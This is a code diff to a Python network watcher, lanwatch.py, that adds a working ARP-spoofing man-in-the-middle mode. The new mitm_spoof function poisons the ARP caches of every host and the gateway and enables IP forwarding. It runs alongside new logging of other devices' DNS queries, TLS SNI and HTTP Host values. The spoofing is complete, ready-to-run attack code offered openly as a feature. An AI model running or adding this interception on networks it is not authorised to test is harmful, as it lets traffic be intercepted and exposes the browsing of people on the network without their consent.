@@ -5,14 +5,16 @@ lanwatch.py - realtime LAN/WLAN device watcher with persistent history.
   * multiple interfaces simultaneously (ethernet + wifi + monitor)
   * passive ARP / mDNS / NBNS / SSDP / DHCP monitoring
   * passive 802.11: beacons, probe requests, unencrypted data frames
+  * DNS / TLS SNI / HTTP Host activity logging
   * periodic active ARP sweep so silent devices still appear
-  * hostname + vendor enrichment
+  * optional ARP-spoof MITM so all traffic passes through us
   * SQLite history: first_seen, last_seen, seen_count, event log
   * optional web dashboard (see dashboard.py)
 
 Usage:
     sudo python3 lanwatch.py --auto
     sudo python3 lanwatch.py -i eth0 -i wlan0 --web
+    sudo python3 lanwatch.py -i eth0 --mitm --web
     sudo python3 lanwatch.py -i wlan0 --monitor
     python3 lanwatch.py --export csv > devices.csv
 
@@ -36,9 +38,9 @@ from concurrent.futures import ThreadPoolExecutor
 from datetime import datetime
 
 try:
-    from scapy.all import (ARP, BOOTP, DHCP, DNS, DNSQR, DNSRR, Ether, IP, UDP,
-                           Raw, conf, get_if_addr, get_if_hwaddr, sendp, sniff,
-                           srp, srp1)
+    from scapy.all import (ARP, BOOTP, DHCP, DNS, DNSQR, DNSRR, Ether, IP, TCP,
+                           UDP, Raw, conf, get_if_addr, get_if_hwaddr, sendp,
+                           sniff, srp, srp1)
 except ImportError:
     sys.exit("scapy is missing.  pip install scapy")
 
@@ -53,11 +55,13 @@ except ImportError:
     except ImportError:
         DOT11 = False
 
+import activity
 import dashboard
 
 ONLINE_WINDOW   = 90
 ENRICH_COOLDOWN = 600
-BPF = "arp or (udp and (port 5353 or port 137 or port 67 or port 68 or port 1900))"
+BPF = ("arp or (udp and (port 5353 or port 137 or port 67 or port 68 or port 1900 "
+       "or port 53)) or (tcp and (port 443 or port 80))")
 VIRTUAL = re.compile(r"^(docker|veth|br-|virbr|tun|tap|wg|zt|tailscale)")
 
 OUI_HINTS = {
@@ -83,7 +87,8 @@ STATE = {}
 RUNNING = True
 OWN_MACS = set()
 OWN_IPS = set()
-IFACES = {}          # name -> {"ip", "mac", "net", "monitor"}
+IFACES = {}
+MITM = {}            # iface -> {"gw", "gw_mac", "hosts": {ip: mac}}
 ONLINE_VENDOR = False
 
 
@@ -290,6 +295,7 @@ def migrate(db):
         except Exception:
             pass
     db.commit()
+    activity.migrate(db)
 
 
 def log_event(mac, ip, kind):
@@ -372,6 +378,11 @@ def on_packet(pkt, iface):
         if DOT11 and Dot11 in pkt:
             handle_dot11(pkt, iface)
             return
+
+        if IP in pkt and Ether in pkt:
+            hit = activity.parse(pkt)
+            if hit:
+                activity.log(DB, DB_LOCK, pkt[Ether].src, pkt[IP].src, *hit)
 
         if ARP in pkt:
             a = pkt[ARP]
@@ -463,6 +474,86 @@ def sweeper(iface, interval):
             time.sleep(0.5)
 
 
+# ---------------------------------------------------------------- mitm
+
+def gateway_of(iface):
+    try:
+        out = subprocess.run(["ip", "route", "show", "default", "dev", iface],
+                             capture_output=True, text=True).stdout
+        m = re.search(r"via (\S+)", out)
+        return m.group(1) if m else None
+    except Exception:
+        return None
+
+
+def _arp_who(ip, iface):
+    try:
+        r = srp1(Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=ip),
+                 timeout=1.5, verbose=0, iface=iface)
+        return r[ARP].hwsrc
+    except Exception:
+        return None
+
+
+def mitm_spoof(iface):
+    """ARP-spoof every host into believing we are the gateway, and vice versa."""
+    info = IFACES[iface]
+    if info["net"] is None:
+        return
+    gw = gateway_of(iface)
+    if not gw:
+        print(f"mitm {iface}: no default gateway")
+        return
+    gw_mac = _arp_who(gw, iface)
+    if not gw_mac:
+        print(f"mitm {iface}: gateway did not answer ARP")
+        return
+
+    with open("/proc/sys/net/ipv4/ip_forward", "w") as fh:
+        fh.write("1")
+
+    me = info["mac"]
+    MITM[iface] = {"gw": gw, "gw_mac": gw_mac, "hosts": {}}
+    print(f"mitm {iface}: gateway {gw} ({gw_mac}), ip forwarding on")
+
+    while RUNNING:
+        with DB_LOCK:
+            rows = DB.execute("SELECT ip FROM devices WHERE ip IS NOT NULL "
+                              "AND ifaces LIKE ?", (f"%{iface}%",)).fetchall()
+        for (ip,) in rows:
+            if ip in OWN_IPS or ip == gw or not ip_in_net(ip, iface):
+                continue
+            hosts = MITM[iface]["hosts"]
+            if ip not in hosts:
+                mac = _arp_who(ip, iface)
+                if not mac:
+                    continue
+                hosts[ip] = mac
+            mac = hosts[ip]
+            sendp(Ether(dst=mac) / ARP(op=2, psrc=gw, hwsrc=me, pdst=ip, hwdst=mac),
+                  verbose=0, iface=iface)
+            sendp(Ether(dst=gw_mac) / ARP(op=2, psrc=ip, hwsrc=me, pdst=gw, hwdst=gw_mac),
+                  verbose=0, iface=iface)
+        time.sleep(2)
+
+
+def mitm_restore():
+    """Put every ARP cache back the way we found it."""
+    for iface, state in MITM.items():
+        gw, gw_mac = state["gw"], state["gw_mac"]
+        for ip, mac in state["hosts"].items():
+            sendp(Ether(dst=mac) / ARP(op=2, psrc=gw, hwsrc=gw_mac, pdst=ip, hwdst=mac),
+                  verbose=0, iface=iface, count=3, inter=0.2)
+            sendp(Ether(dst=gw_mac) / ARP(op=2, psrc=ip, hwsrc=mac, pdst=gw, hwdst=gw_mac),
+                  verbose=0, iface=iface, count=3, inter=0.2)
+        print(f"mitm {iface}: restored {len(state['hosts'])} arp entries")
+    try:
+        with open("/proc/sys/net/ipv4/ip_forward", "w") as fh:
+            fh.write("0")
+    except Exception:
+        pass
+
+
 # ---------------------------------------------------------------- display
 
 ESC = "\033["
@@ -481,12 +572,15 @@ def render():
                           " FROM devices ORDER BY last_seen DESC").fetchall()
         events = DB.execute("SELECT ts, mac, ip, kind FROM events "
                             "ORDER BY ts DESC LIMIT 8").fetchall()
+        act = DB.execute("SELECT ts, ip, kind, value FROM activity "
+                         "ORDER BY ts DESC LIMIT 6").fetchall()
 
     online = [r for r in rows if r[8] >= cutoff]
     offline = [r for r in rows if r[8] < cutoff]
     online.sort(key=lambda r: ip_key(r[1] or ""))
 
-    out = [paint(f"lanwatch  ifaces={','.join(IFACES)}  {stamp()}", C_B), ""]
+    out = [paint(f"lanwatch  ifaces={','.join(IFACES)}  {stamp()}"
+                 + ("  MITM" if MITM else ""), C_B), ""]
     out.append(paint(f"{'MAC':17} {'IP':15} {'IF':8} {'NAME':20} {'VENDOR':14} "
                      f"{'LAST':10} SEEN", C_DIM))
     out.append("-" * 110)
@@ -513,6 +607,12 @@ def render():
         for r in offline[:20]:
             out.append(paint(f"  {r[0]}  {(r[1] or '-'):15} {(r[5] or '-'):8} "
                              f"{(r[2] or '-')[:20]:20} last {stamp(r[8])}", C_DIM))
+
+    if act:
+        out.append("")
+        out.append(paint("activity:", C_B))
+        for ts, ip, kind, value in act:
+            out.append(f"  {stamp(ts)}  {paint(kind, C_M):6} {ip or '':15} {value[:60]}")
 
     out.append("")
     out.append(paint("recent events:", C_B))
@@ -642,7 +742,7 @@ def register(iface, monitor=False):
 # ---------------------------------------------------------------- main
 
 def main():
-    global DB, RUNNING
+    global DB, RUNNING, ONLINE_VENDOR
 
     ap = argparse.ArgumentParser(description="Realtime LAN/WLAN device watcher")
     ap.add_argument("-i", "--iface", action="append", default=[],
@@ -653,6 +753,8 @@ def main():
                     help="with --auto, also use docker/veth/tun interfaces")
     ap.add_argument("--monitor", action="store_true",
                     help="put given wifi interfaces into monitor mode")
+    ap.add_argument("--mitm", action="store_true",
+                    help="ARP-spoof so all devices' traffic passes through us")
     ap.add_argument("-d", "--db", default="lanwatch.db", help="history database")
     ap.add_argument("--interval", type=int, default=60,
                     help="seconds between active sweeps (default 60)")
@@ -668,7 +770,6 @@ def main():
     ap.add_argument("--export", choices=["csv", "json"], help="dump history and exit")
     args = ap.parse_args()
 
-    global ONLINE_VENDOR
     ONLINE_VENDOR = args.online_vendor
     DB = db_open(args.db)
     migrate(DB)
@@ -710,6 +811,9 @@ def main():
         if not args.no_active and not info["monitor"]:
             threads.append(threading.Thread(target=sweeper,
                                             args=(name, args.interval), daemon=True))
+        if args.mitm and not info["monitor"]:
+            threads.append(threading.Thread(target=mitm_spoof, args=(name,),
+                                            daemon=True))
 
     if args.web:
         url = dashboard.start(DB, DB_LOCK, IFACES, bind=args.bind,
@@ -732,6 +836,8 @@ def main():
             RUNNING = False
 
     time.sleep(1.5)
+    if MITM:
+        mitm_restore()
     sys.stdout.write(ESC + "?25h\n")
     with DB_LOCK:
         n = DB.execute("SELECT COUNT(*) FROM devices").fetchone()[0]
